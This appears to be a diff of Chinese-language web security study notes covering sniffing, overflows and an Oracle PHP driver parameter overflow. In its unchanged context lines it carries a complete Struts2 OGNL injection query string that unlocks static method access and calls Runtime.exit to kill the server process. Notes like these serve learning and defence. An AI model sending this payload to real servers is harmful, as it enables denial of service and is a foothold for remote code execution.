@@ -31,7 +31,7 @@ https ssl tls 可防范此问题
 # 高级攻击
 ## sniffer端口扫描
 ## 缓存溢出
-struts2 ognl 溢出 直接获得shell
+struts2 ognl 溢出 直接获得shell。 
 
 OGNL引擎代码转义
 
@@ -45,4 +45,5 @@ OGNL引擎代码转义
 ?('#_memberAccess['allowStaticMethodAccess']')(meh)=true&(aaa)(('#context['xwork.MethodAccessor.denyMethodExecution']=#foo')(#foo=new%20java.lang.Boolean("false")))&(asdf)(('#rt.exit(1)')(#rt=@java.lang.Runtime@getRuntime()))=1
 
 
+oracle php 驱动 参数过大导致溢出，限制参数大小可防范。
 
